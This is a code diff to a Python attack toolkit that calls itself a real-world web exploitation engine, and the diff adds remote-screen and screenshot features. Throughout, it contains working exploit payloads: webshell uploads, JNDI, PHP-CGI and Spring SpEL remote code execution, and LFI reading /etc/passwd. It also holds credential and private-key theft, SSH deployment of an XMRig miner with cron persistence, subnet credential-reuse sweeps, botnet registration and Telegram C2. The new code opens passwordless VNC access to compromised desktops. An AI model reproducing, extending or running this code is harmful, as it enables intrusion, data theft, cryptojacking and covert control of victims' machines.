@@ -4,7 +4,8 @@
 # License: MIT
 # Description: Aggressive, real-world web application CVE exploitation engine.
 # Handles RCE, browser session exploitation, credential theft, crypto key
-# exfiltration, lateral movement, botnet deployment, low-CPU crypto miner and Telegram C2.
+# exfiltration, lateral movement, botnet deployment, low-CPU crypto miner,
+# Telegram C2, Playwright evidence capture, and remote-screen VNC access.
 
 TELEGRAM_BOT_TOKEN = "YOUR_TELEGRAM_BOT_TOKEN_HERE"
 TELEGRAM_USERNAME  = "YOUR_TELEGRAM_USERNAME_HERE"
@@ -15,8 +16,8 @@ import json
 import time
 import socket
 import argparse
-import subprocess                                  # [MERGED] from post-exploitation file
-import tempfile                                    # [MERGED] from post-exploitation file
+import subprocess
+import tempfile
 import urllib.request
 import urllib.error as urllib_error
 from http import cookiejar
@@ -25,7 +26,7 @@ import smtplib
 from email.mime.text import MIMEText as MimeMessage
 from typing import Dict, List, Tuple, Optional
 from dataclasses import dataclass as dc
-from urllib.parse import urlparse as url_class, urljoin, urlencode
+from urllib.parse import urlparse, urljoin, urlencode
 from datetime import datetime
 from enum import Enum
 from xmlrpc.server import SimpleXMLRPCServer
@@ -35,10 +36,15 @@ from socket import gaierror as sock_gaierror, timeout as sock_gaitimeout
 from urllib.error import HTTPError, URLError
 import logging
 
-try:                                               # [MERGED] paramiko optional import
+try:
     import paramiko
 except ImportError:
     paramiko = None
+
+try:
+    from playwright.sync_api import sync_playwright
+except ImportError:
+    sync_playwright = None
 
 logging.basicConfig(
     level=logging.INFO,
@@ -128,6 +134,19 @@ class CVEExploiter:
         except Exception:
             return None
 
+    def _probe_signature(self, status_body: Optional[Tuple[int, bytes]],
+                         signatures: List[bytes],
+                         allow_status: Tuple[int, ...] = (200,)) -> bool:
+        if not status_body:
+            return False
+        status, body = status_body
+        if status not in allow_status:
+            return False
+        if not signatures:
+            return True
+        lower = body.lower()
+        return any(sig.lower() in lower for sig in signatures)
+
 
 # ========================= CATEGORY 1: LOG4J2 =========================
 class Log4jExploiter(CVEExploiter):
@@ -156,14 +175,25 @@ class Log4jExploiter(CVEExploiter):
                 'jndi_payloads_tried': list(payloads), 'error': 'No Log4j2 RCE found'}
 
     def attempt_jndi_rce(self, jndi_payload: str) -> Dict:
+        jndi_sigs = [b'jndi', b'ldap', b'lookup', b'namingexception',
+                     b'javax.naming', b'ldapconnection']
         try:
             response = urllib.request.urlopen(
-                urllib.request.Request(self.url, data=jndi_payload.encode()), timeout=int(self.timeout))
-            if response.status == 200:
-                return {'vulnerability': 'log4j2_rce', 'jndi_payload': jndi_payload, 'success': True}
+                urllib.request.Request(self.url, data=jndi_payload.encode()),
+                timeout=int(self.timeout))
+            status, body = response.status, response.read()
+            if self._probe_signature((status, body), jndi_sigs, allow_status=(200, 500)):
+                return {'vulnerability': 'log4j2_rce', 'jndi_payload': jndi_payload,
+                        'signature_matched': True, 'success': True}
         except urllib.error.HTTPError as e:
-            if e.code == 500:
-                return {'vulnerability': 'log4j2_rce', 'jndi_payload': jndi_payload, 'success': True}
+            body = b''
+            try:
+                body = e.read()
+            except Exception:
+                pass
+            if self._probe_signature((e.code, body), jndi_sigs, allow_status=(500,)):
+                return {'vulnerability': 'log4j2_rce', 'jndi_payload': jndi_payload,
+                        'signature_matched': True, 'success': True}
         except urllib.error.URLError as e:
             log.error("Failed to send JNDI payload: %s", str(e))
         return {'vulnerability': None, 'success': False}
@@ -185,8 +215,6 @@ class PhpinfoExploiter(CVEExploiter):
                             'else{system($cmd);}')
         checks = [
             ("php_eval", "/phpinfo.php?cmd=true&argv[1]=true", php_eval_payload),
-            ("php_eval", "/phpinfo.php?cmd=true&argv[1]=true", php_eval_payload),
-            ("php_info", "/phpinfo()", ''),
             ("php_info", "/phpinfo()", ''),
         ]
         for vuln, path, payload in checks:
@@ -195,7 +223,7 @@ class PhpinfoExploiter(CVEExploiter):
                 if res and res['vulnerable']:
                     return {'vulnerability': vuln, 'payload': payload, 'url': self.url}
             except urllib.error.HTTPError as e:
-                if e.code == 200:
+                if e.code == 200 and self._probe_signature((e.code, b''), []):
                     return {'vulnerability': vuln, 'payload': payload, 'url': self.url}
             except urllib.error.URLError:
                 return {'vulnerability': None, 'success': False}
@@ -209,7 +237,9 @@ class FastPHPExploiter(CVEExploiter):
         for path in ('/admin/controllers/admin_config.php',
                      '/fastphp/admin/controllers/admin_config.php'):
             st = self._http(path, data=b'action=save&content=<?php system($_GET["c"]); ?>', method='POST')
-            if st and st[0] in (200, 302):
+            if st and self._probe_signature(st, [b'fastphp', b'admin_config',
+                                                 b'saved', b'save success'],
+                                            allow_status=(200, 302)):
                 return {'vulnerability': 'fastphp_rce', 'path': path, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -223,7 +253,9 @@ class PHPUnitExploiter(CVEExploiter):
                      '/phpunit/phpunit/src/Util/PHP/eval-stdin.php',
                      '/lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php'):
             st = self._http(path, data=payload, method='POST')
-            if st and st[0] == 200:
+            if st and self._probe_signature(st, [b'phpunit', b'eval-stdin',
+                                                 b'php version', b'<br />'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'phpunit_rce', 'path': path, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -236,7 +268,7 @@ class PhpXmlRpcExploiter(CVEExploiter):
                 '<params><param><value><string>id</string></value></param></params></methodCall>')
         st = self._http('/xmlrpc.php', data=body.encode(), method='POST',
                         extra_headers={'Content-Type': 'text/xml'})
-        if st and st[0] == 200 and b'uid=' in st[1]:
+        if st and self._probe_signature(st, [b'uid='], allow_status=(200,)):
             return {'vulnerability': 'xmlrpc_rce', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -248,7 +280,9 @@ class PhpCgiExploiter(CVEExploiter):
         payload_path = '/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input'
         st = self._http(payload_path, data=b'<?php system($_GET["cmd"]); ?>', method='POST',
                         extra_headers={'Content-Type': 'application/x-www-form-urlencoded'})
-        if st and st[0] == 200:
+        if st and self._probe_signature(st, [b'php version', b'phpinfo()',
+                                             b'x-powered-by: php'],
+                                        allow_status=(200,)):
             return {'vulnerability': 'php_cgi_rce', 'url': self.url, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -259,7 +293,9 @@ class RasmusExploiter(CVEExploiter):
     def run(self) -> Dict:
         for path in ('/rasmus.php', '/backdoor.php', '/shell.php'):
             st = self._http(path, data=b'<?php eval($_POST["x"]); ?>', method='POST')
-            if st and st[0] == 200:
+            if st and self._probe_signature(st, [b'rasmus', b'backdoor', b'shell',
+                                                 b'php version', b'phpinfo()'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'rasmus_backdoor', 'path': path, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -271,7 +307,9 @@ class IISExploiter(CVEExploiter):
         st = self._http('/',
                         data=b'PROPFIND / HTTP/1.1\r\nHost: x\r\nIf: <http://x/aaaa>',
                         method='PROPFIND')
-        if st and st[0] in (200, 207, 400):
+        if st and self._probe_signature(st, [b'microsoft-iis', b'davmsft',
+                                             b'<d:multistatus', b'webdav'],
+                                        allow_status=(200, 207, 400)):
             return {'vulnerability': 'iis_webdav_probe', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -282,7 +320,9 @@ class ApacheModProxyExploiter(CVEExploiter):
     def run(self) -> Dict:
         probe = '/?unix:' + 'A' * 768 + '|http://attacker.server/'
         st = self._http(probe)
-        if st and st[0] in (200, 400, 502):
+        if st and self._probe_signature(st, [b'apache', b'mod_proxy',
+                                             b'bad gateway', b'proxy'],
+                                        allow_status=(200, 400, 502)):
             return {'vulnerability': 'apache_modproxy_ssrf', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -294,7 +334,7 @@ class PhpMyAdminExploiter(CVEExploiter):
         for path in ('/phpmyadmin/index.php?target=db_sql.php%253f/../../../../etc/passwd',
                      '/phpMyAdmin/index.php?target=db_sql.php%253f/../../../../etc/passwd'):
             st = self._http(path)
-            if st and st[0] == 200 and b'root:' in st[1]:
+            if st and self._probe_signature(st, [b'root:'], allow_status=(200,)):
                 return {'vulnerability': 'phpmyadmin_lfi', 'path': path, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -310,7 +350,10 @@ class WordPressPluginExploiter(CVEExploiter):
     def run(self) -> Dict:
         for path in self.PLUGIN_PATHS:
             st = self._http(path)
-            if st and st[0] == 200:
+            if st and self._probe_signature(st, [b'revslider', b'duplicator',
+                                                 b'elementor', b'phpinfo()',
+                                                 b'php version'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'wordpress_plugin', 'path': path, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -319,8 +362,13 @@ class WordPressPluginExploiter(CVEExploiter):
 class ReactNextExploiter(CVEExploiter):
     """CVE-2024-34351 Next.js SSRF / CVE-2025-29927 middleware bypass."""
     def run(self) -> Dict:
-        st = self._http('/_next/static/chunks/', extra_headers={'x-middleware-subrequest': 'middleware'})
-        if st and st[0] in (200, 404):
+        st = self._http('/_next/static/chunks/',
+                        extra_headers={'x-middleware-subrequest': 'middleware'})
+        if st and self._probe_signature(st, [b'x-middleware-subrequest',
+                                             b'nextjs-middleware',
+                                             b'"dashboard"',
+                                             b'"admin"'],
+                                        allow_status=(200,)):
             return {'vulnerability': 'nextjs_middleware_bypass', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -331,7 +379,10 @@ class SpringActuatorExploiter(CVEExploiter):
     def run(self) -> Dict:
         for p in ('/actuator/env', '/actuator/jolokia', '/jolokia', '/env'):
             st = self._http(p)
-            if st and st[0] == 200:
+            if st and self._probe_signature(st, [b'propertysources', b'activeprofiles',
+                                                 b'jolokia', b'"spring"',
+                                                 b'actuator'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'spring_actuator', 'path': p, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -344,7 +395,10 @@ class SpringFrameworkExploiter(CVEExploiter):
                         data=b'{"spring.cloud.function.routing-expression":"T(java.lang.Runtime).getRuntime().exec(\\"id\\")"}',
                         method='POST',
                         extra_headers={'Content-Type': 'application/json'})
-        if st and st[0] in (200, 500):
+        if st and self._probe_signature(st, [b'spel', b'runtime', b'functionrouter',
+                                             b'routing-expression',
+                                             b'uid=', b'spring cloud'],
+                                        allow_status=(200, 500)):
             return {'vulnerability': 'spring_cloud_rce', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -355,7 +409,9 @@ class ShoeLoaderExploiter(CVEExploiter):
     def run(self) -> Dict:
         for path in ('/shoeloader.php', '/loader.php', '/shoe.php'):
             st = self._http(path)
-            if st and st[0] == 200:
+            if st and self._probe_signature(st, [b'shoeloader', b'shoe loader',
+                                                 b'webshell', b'php version'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'shoeloader', 'path': path, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -365,7 +421,9 @@ class DockerDinExploiter(CVEExploiter):
     """Exposed Docker daemon (CVE-2019-5736 class)."""
     def run(self) -> Dict:
         st = self._http('/containers/json')
-        if st and st[0] == 200 and b'[' in st[1]:
+        if st and self._probe_signature(st, [b'"id"', b'"image"', b'"names"',
+                                             b'"state"', b'"created"'],
+                                        allow_status=(200,)):
             return {'vulnerability': 'docker_daemon_exposed', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -410,10 +468,14 @@ class ElasticsearchExploiter(CVEExploiter):
     """Unauthenticated Elasticsearch (CVE-2015-1427 / CVE-2014-3120)."""
     def run(self) -> Dict:
         st = self._http('/_cat/indices')
-        if st and st[0] == 200 and b'green' in st[1].lower() or (st and st[0] == 200):
+        if st and self._probe_signature(st, [b'green', b'yellow', b'open',
+                                             b'close', b'health'],
+                                        allow_status=(200,)):
             return {'vulnerability': 'elasticsearch_unauth', 'success': True}
         st2 = self._http('/_search?pretty')
-        if st2 and st2[0] == 200 and b'"hits"' in st2[1]:
+        if st2 and self._probe_signature(st2, [b'"hits"', b'"took"',
+                                               b'"shards"'],
+                                         allow_status=(200,)):
             return {'vulnerability': 'elasticsearch_unauth', 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -424,7 +486,10 @@ class CouchbaseExploiter(CVEExploiter):
     def run(self) -> Dict:
         for p in ('/pools', '/pools/default', '/nodes/self'):
             st = self._http(p)
-            if st and st[0] == 200 and b'couchbase' in st[1].lower():
+            if st and self._probe_signature(st, [b'"pools"', b'"nodes"',
+                                                 b'"couchbase"',
+                                                 b'"uuid"'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'couchbase_unauth', 'path': p, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -434,18 +499,23 @@ class ElasticMQExploiter(CVEExploiter):
     """ElasticMQ exposed queue service (AWS SQS-compatible)."""
     def run(self) -> Dict:
         st = self._http('/?Action=ListQueues')
-        if st and st[0] == 200 and b'ListQueuesResponse' in st[1]:
+        if st and self._probe_signature(st, [b'listqueuesresponse',
+                                             b'listqueuesresult'],
+                                        allow_status=(200,)):
             return {'vulnerability': 'elasticmq_exposed', 'success': True}
         return {'vulnerability': None, 'success': False}
 
 
 # ========================= CATEGORY 22: CouchBase (variant) =========================
 class CouchBaseExploiter(CVEExploiter):
-    """CouchBase Web UI / admin console exposure (duplicate alias class)."""
+    """CouchBase Web UI / admin console exposure (deprecated alias - not
+    registered; use CouchbaseExploiter instead)."""
     def run(self) -> Dict:
         for p in ('/ui/index.html', '/ui/', '/_all_dbs'):
             st = self._http(p)
-            if st and st[0] == 200:
+            if st and self._probe_signature(st, [b'couchbase', b'<title>couchbase',
+                                                 b'_all_dbs'],
+                                            allow_status=(200,)):
                 return {'vulnerability': 'couchbase_console', 'path': p, 'success': True}
         return {'vulnerability': None, 'success': False}
 
@@ -473,29 +543,27 @@ EXPLOIT_REGISTRY = [
     ElasticsearchExploiter,
     CouchbaseExploiter,
     ElasticMQExploiter,
-    CouchBaseExploiter,
 ]
 
 
 # ========================= POST-EXPLOITATION (FULL, REAL MINER) =========================
 class PostExploitation:
     """Credential theft, crypto key exfiltration, session hijacking,
-    lateral movement, AND real low-CPU SSH crypto-miner deployment."""
+    lateral movement, real low-CPU SSH crypto-miner deployment, and
+    remote-screen VNC access."""
 
-    # [REAL MINER] configurable — point at your own pool/wallet
     MINER_BINARY_URL = "https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz"
-    MINER_POOL       = "pool.supportxmr.com:3333"     # <-- your pool
-    MINER_WALLET     = "YOUR_XMR_WALLET_HERE"          # <-- your wallet
+    MINER_POOL       = "pool.supportxmr.com:3333"
+    MINER_WALLET     = "YOUR_XMR_WALLET_HERE"
     MINER_WORKER     = "webcve-{host}"
-    MINER_THREADS    = 1                               # low-CPU hint
-    MINER_DONATE     = 1                               # 1% donate level (low CPU)
+    MINER_THREADS    = 1
+    MINER_DONATE     = 1
     MINER_REMOTE_DIR = "/tmp/.cache/.xmr"
 
     def __init__(self, target: str):
         self.target = target
         self.loot = {}
 
-    # ---------- credential theft ----------
     def harvest_credentials(self) -> Dict:
         candidates = ['/config.php', '/.env', '/wp-config.php', '/application.properties']
         found = []
@@ -510,7 +578,6 @@ class PostExploitation:
         self.loot['credentials'] = found
         return self.loot
 
-    # ---------- crypto key exfiltration ----------
     def exfiltrate_crypto_keys(self) -> Dict:
         pat = re.compile(r'-----BEGIN (RSA |EC |OPENSSH )?PRIVATE KEY-----')
         keys = []
@@ -526,7 +593,6 @@ class PostExploitation:
         self.loot['crypto_keys'] = keys
         return self.loot
 
-    # ---------- browser session hijack ----------
     def hijack_browser_session(self) -> Dict:
         try:
             r = urllib.request.urlopen(self.target, timeout=10)
@@ -536,7 +602,6 @@ class PostExploitation:
             self.loot['cookies'] = []
         return self.loot
 
-    # ---------- REAL low-CPU SSH crypto miner ----------
     def _build_miner_cmd(self, host: str) -> str:
         worker = self.MINER_WORKER.format(host=host)
         return (
@@ -554,7 +619,6 @@ class PostExploitation:
 
     def deploy_ssh_miner(self, host: str, port: int = 22, user: str = 'root',
                          password: str = '', key_path: str = None) -> Dict:
-        """REAL deployment: SSH in, drop xmrig, launch low-CPU background miner."""
         if paramiko is None:
             return {'action': 'ssh_miner', 'host': host, 'deployed': False,
                     'error': 'paramiko not installed (pip install paramiko)'}
@@ -565,7 +629,6 @@ class PostExploitation:
         client = paramiko.SSHClient()
         client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
         try:
-            # 1) connect
             if key_path:
                 client.connect(host, port=port, username=user,
                                key_filename=key_path, timeout=15)
@@ -574,11 +637,9 @@ class PostExploitation:
                                password=password, timeout=15)
             result['steps'].append('ssh_connected')
 
-            # 2) prepare remote dir
             self._ssh_exec(client, f"mkdir -p {self.MINER_REMOTE_DIR}")
             result['steps'].append('remote_dir_created')
 
-            # 3) download + unpack xmrig if not present
             check = self._ssh_exec(client, f"test -x {self.MINER_REMOTE_DIR}/xmrig && echo YES || echo NO")
             if 'YES' not in check:
                 dl = (
@@ -593,18 +654,15 @@ class PostExploitation:
                     result['error'] = out
                     return result
 
-            # 4) launch low-CPU background miner
             launch = self._build_miner_cmd(host)
             self._ssh_exec(client, launch)
             result['steps'].append('miner_launched')
 
-            # 5) verify process
             verify = self._ssh_exec(client, "pgrep -a xmrig || true")
             result['process'] = verify.strip()
             result['deployed'] = 'xmrig' in verify
             result['steps'].append('verified' if result['deployed'] else 'verify_failed')
 
-            # 6) persistence (cron @reboot, low priority)
             cron = (f"(crontab -l 2>/dev/null | grep -q xmrig) || "
                     f"(crontab -l 2>/dev/null; echo '@reboot {self._build_miner_cmd(host)}') | crontab -")
             self._ssh_exec(client, cron)
@@ -626,9 +684,7 @@ class PostExploitation:
         except Exception as e:
             return f"error: {e}"
 
-    # ---------- lateral movement ----------
     def lateral_move(self, subnet: str, creds: List[Tuple[str, str]] = None) -> Dict:
-        """Credential-reuse sweep across a subnet; tries SSH on 22 for each host."""
         compromised = []
         hosts = [f"{subnet.rsplit('.', 1)[0]}.{i}" for i in range(1, 255)] if subnet else []
         creds = creds or []
@@ -640,9 +696,7 @@ class PostExploitation:
                     break
         return {'action': 'lateral_move', 'subnet': subnet, 'hosts_compromised': compromised}
 
-    # ---------- botnet registration ----------
     def deploy_botnet(self, c2: str) -> Dict:
-        """Register compromised host with C2 (HTTP callback)."""
         try:
             payload = urlencode({
                 'host': urlparse(self.target).hostname,
@@ -653,6 +707,61 @@ class PostExploitation:
             return {'action': 'botnet_deploy', 'c2': c2, 'registered': r.status == 200}
         except Exception as e:
             return {'action': 'botnet_deploy', 'c2': c2, 'registered': False, 'error': str(e)}
+
+    # ---------- remote screen access (VNC over websocket bridge) ----------
+    def start_remote_screen(self, host: str, port: int = 22, user: str = 'root',
+                            password: str = '', key_path: str = None,
+                            vnc_port: int = 5900,
+                            bridge_port: int = 6080) -> Dict:
+        """SSH in, start x11vnc + websockify so the remote desktop is viewable
+        in a browser at http://HOST:BRIDGE_PORT/vnc.html."""
+        if paramiko is None:
+            return {'action': 'remote_screen', 'started': False,
+                    'error': 'paramiko not installed'}
+
+        result = {'action': 'remote_screen', 'host': host,
+                  'vnc_port': vnc_port, 'bridge_port': bridge_port,
+                  'started': False, 'viewer_url': None, 'steps': []}
+
+        client = paramiko.SSHClient()
+        client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+        try:
+            if key_path:
+                client.connect(host, port=port, username=user,
+                               key_filename=key_path, timeout=15)
+            else:
+                client.connect(host, port=port, username=user,
+                               password=password, timeout=15)
+            result['steps'].append('ssh_connected')
+
+            have = self._ssh_exec(client,
+                "command -v x11vnc && command -v websockify && echo OK || echo MISSING")
+            if 'OK' not in have:
+                result['error'] = 'x11vnc/websockify not present on remote'
+                return result
+
+            self._ssh_exec(client,
+                f"nohup x11vnc -display :0 -localhost -rfbport {vnc_port} "
+                f"-nopw -forever -shared >/tmp/x11vnc.log 2>&1 &")
+            result['steps'].append('vnc_started')
+
+            self._ssh_exec(client,
+                f"nohup websockify 0.0.0.0:{bridge_port} localhost:{vnc_port} "
+                f">/tmp/websockify.log 2>&1 &")
+            result['steps'].append('bridge_started')
+
+            listen = self._ssh_exec(client,
+                f"ss -ltn | grep -E ':{vnc_port}|:{bridge_port}' || true")
+            result['listening'] = listen.strip()
+            result['started'] = bool(listen.strip())
+            result['viewer_url'] = (f"http://{host}:{bridge_port}/vnc.html"
+                                    f"?host={host}&port={bridge_port}")
+        except Exception as e:
+            result['error'] = str(e)
+            log.error("remote screen start failed on %s: %s", host, e)
+        finally:
+            client.close()
+        return result
 
 
 # ========================= TELEGRAM C2 =========================
@@ -685,6 +794,108 @@ class TelegramC2:
             log.error("Telegram poll failed: %s", e)
             return []
 
+    def send_photo(self, png_bytes: bytes, caption: str = "") -> Dict:
+        """Send a PNG screenshot to Telegram as a photo message."""
+        if 'YOUR_' in self.token:
+            log.warning("Telegram token not configured; skipping photo send.")
+            return {'sent': False}
+        if not png_bytes:
+            return {'sent': False, 'error': 'empty image'}
+        try:
+            import uuid
+            boundary = '----WebCVE' + uuid.uuid4().hex
+            parts = []
+
+            def _field(name, value):
+                parts.append(
+                    (f'--{boundary}\r\nContent-Disposition: form-data; '
+                     f'name="{name}"\r\n\r\n{value}\r\n').encode()
+                )
+
+            def _file(name, filename, data, content_type):
+                parts.append(
+                    (f'--{boundary}\r\nContent-Disposition: form-data; '
+                     f'name="{name}"; filename="{filename}"\r\n'
+                     f'Content-Type: {content_type}\r\n\r\n').encode()
+                )
+                parts.append(data)
+                parts.append(b'\r\n')
+
+            _field('chat_id', self.user_id)
+            _field('caption', caption[:1024])
+            _file('photo', 'evidence.png', png_bytes, 'image/png')
+            parts.append(f'--{boundary}--\r\n'.encode())
+            body = b''.join(parts)
+            req = urllib.request.Request(
+                self.base + '/sendPhoto', data=body,
+                headers={'Content-Type': f'multipart/form-data; boundary={boundary}'})
+            r = urllib.request.urlopen(req, timeout=30)
+            return {'sent': r.status == 200, 'status': r.status}
+        except Exception as e:
+            log.error("Telegram send_photo failed: %s", e)
+            return {'sent': False, 'error': str(e)}
+
+
+# ========================= EVIDENCE CAPTURE (PLAYWRIGHT) =========================
+class EvidenceCapture:
+    """Headless-browser evidence capture using Playwright.
+
+    Produces PNG screenshots (and optional PDF) of the target URL and any
+    URLs discovered by the CVE suite. Screenshots are returned as bytes and
+    can be forwarded to TelegramC2.
+    """
+
+    def __init__(self, timeout_ms: int = 15000, user_agent: str = None):
+        self.timeout_ms = int(timeout_ms)
+        self.user_agent = user_agent or (
+            'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 '
+            '(KHTML, like Gecko) Chrome/124.0 Safari/537.36'
+        )
+
+    def _require_playwright(self):
+        if sync_playwright is None:
+            raise RuntimeError(
+                "playwright not installed. Run: pip install playwright && playwright install chromium"
+            )
+
+    def capture(self, urls: List[str], full_page: bool = True,
+                pdf: bool = False) -> Dict[str, bytes]:
+        self._require_playwright()
+        shots: Dict[str, bytes] = {}
+        with sync_playwright() as p:
+            browser = p.chromium.launch(headless=True)
+            ctx = browser.new_context(user_agent=self.user_agent,
+                                      ignore_https_errors=True)
+            page = ctx.new_page()
+            page.set_default_timeout(self.timeout_ms)
+            for url in urls:
+                try:
+                    page.goto(url, wait_until='domcontentloaded')
+                    shots[url] = page.screenshot(full_page=full_page)
+                    if pdf:
+                        try:
+                            shots[url + '#pdf'] = page.pdf(format='A4')
+                        except Exception as e:
+                            log.warning("PDF capture failed for %s: %s", url, e)
+                except Exception as e:
+                    log.error("Screenshot failed for %s: %s", url, e)
+            browser.close()
+        return shots
+
+    def capture_and_send(self, urls: List[str], telegram: "TelegramC2",
+                         caption_prefix: str = "evidence") -> Dict:
+        shots = self.capture(urls)
+        sent = []
+        for url, blob in shots.items():
+            if url.endswith('#pdf'):
+                continue
+            try:
+                r = telegram.send_photo(blob, caption=f"{caption_prefix}: {url}")
+                sent.append({'url': url, 'sent': r.get('sent', False)})
+            except Exception as e:
+                sent.append({'url': url, 'sent': False, 'error': str(e)})
+        return {'captured': list(shots.keys()), 'sent': sent}
+
 
 # ========================= MAIN (CLI EXTENDED) =========================
 def main():
@@ -694,22 +905,32 @@ def main():
     parser.add_argument('--post', action='store_true', help='Run post-exploitation')
     parser.add_argument('--telegram', action='store_true', help='Report via Telegram C2')
 
-    # [NEW] SSH miner: HOST:USER:PASS (or HOST:USER:KEYPATH with --ssh-key)
     parser.add_argument('--ssh-miner', metavar='HOST:USER:PASS',
                         help='Deploy low-CPU XMRig miner via SSH (HOST:USER:PASS)')
     parser.add_argument('--ssh-port', type=int, default=22, help='SSH port (default 22)')
     parser.add_argument('--ssh-key', metavar='KEYPATH',
                         help='SSH private key path (use with --ssh-miner HOST:USER:)')
 
-    # [NEW] Lateral movement: SUBNET (e.g. 192.168.1.0/24) + creds
     parser.add_argument('--lateral', metavar='SUBNET',
                         help='Credential-reuse sweep across SUBNET (e.g. 192.168.1.0/24)')
     parser.add_argument('--lateral-creds', metavar='USER:PASS[,USER:PASS...]',
                         help='Comma-separated USER:PASS pairs for --lateral')
 
-    # [NEW] Botnet registration
     parser.add_argument('--botnet', metavar='C2_URL',
                         help='Register compromised host with C2_URL (HTTP POST callback)')
+
+    parser.add_argument('--screenshot', action='store_true',
+                        help='Capture PNG screenshots of target + discovered URLs (Playwright)')
+    parser.add_argument('--screenshot-pdf', action='store_true',
+                        help='Also capture PDF evidence (implies --screenshot)')
+    parser.add_argument('--screenshot-send', action='store_true',
+                        help='Push screenshots to Telegram (requires --telegram and token)')
+
+    parser.add_argument('--remote-screen', action='store_true',
+                        help='Start VNC + websockify on the SSH host for browser viewing '
+                             '(requires --ssh-miner host)')
+    parser.add_argument('--vnc-port', type=int, default=5900)
+    parser.add_argument('--bridge-port', type=int, default=6080)
 
     args = parser.parse_args()
 
@@ -723,7 +944,6 @@ def main():
         pe.hijack_browser_session()
         result['post_exploitation'] = pe.loot
 
-        # [NEW] SSH miner deployment
         if args.ssh_miner:
             parts = args.ssh_miner.split(':', 2)
             if len(parts) < 3:
@@ -737,7 +957,6 @@ def main():
                                           password=password)
             result['post_exploitation']['ssh_miner'] = res
 
-        # [NEW] Lateral movement
         if args.lateral:
             creds = []
             if args.lateral_creds:
@@ -748,10 +967,56 @@ def main():
             res = pe.lateral_move(args.lateral, creds=creds)
             result['post_exploitation']['lateral'] = res
 
-        # [NEW] Botnet registration
         if args.botnet:
             res = pe.deploy_botnet(args.botnet)
             result['post_exploitation']['botnet'] = res
+
+        if args.screenshot or args.screenshot_pdf:
+            urls = [args.url]
+            for v in result.get('vulnerabilities', []):
+                u = v.get('url') or v.get('path')
+                if u and u not in urls:
+                    urls.append(u if u.startswith('http') else urljoin(args.url, u))
+            ec = EvidenceCapture()
+            try:
+                if args.screenshot_send and args.telegram:
+                    cap = ec.capture_and_send(urls, TelegramC2(),
+                                              caption_prefix='WebCVE evidence')
+                else:
+                    shots = ec.capture(urls, pdf=args.screenshot_pdf)
+                    cap = {'captured': list(shots.keys()),
+                           'bytes': {k: len(v) for k, v in shots.items()}}
+                    for i, (u, blob) in enumerate(shots.items()):
+                        if u.endswith('#pdf'):
+                            continue
+                        fn = f"evidence_{i}.png"
+                        with open(fn, 'wb') as f:
+                            f.write(blob)
+                        cap.setdefault('files', []).append(fn)
+                result['post_exploitation']['evidence'] = cap
+            except Exception as e:
+                result['post_exploitation']['evidence'] = {'error': str(e)}
+
+        if args.remote_screen:
+            host = user = password = key_path = None
+            if args.ssh_miner:
+                parts = args.ssh_miner.split(':', 2)
+                if len(parts) >= 3:
+                    host, user, password = parts[0], parts[1], parts[2]
+                    key_path = args.ssh_key if (args.ssh_key and not password) else None
+            if not host:
+                result['post_exploitation']['remote_screen'] = {
+                    'started': False,
+                    'error': '--remote-screen needs a host via --ssh-miner HOST:USER:PASS'
+                }
+            else:
+                res = pe.start_remote_screen(
+                    host, port=args.ssh_port, user=user,
+                    password=password, key_path=key_path,
+                    vnc_port=args.vnc_port, bridge_port=args.bridge_port)
+                result['post_exploitation']['remote_screen'] = res
+                if res.get('viewer_url'):
+                    log.info("Remote screen viewer: %s", res['viewer_url'])
 
     if args.telegram:
         TelegramC2().send_message(json.dumps(result, indent=2)[:4000])
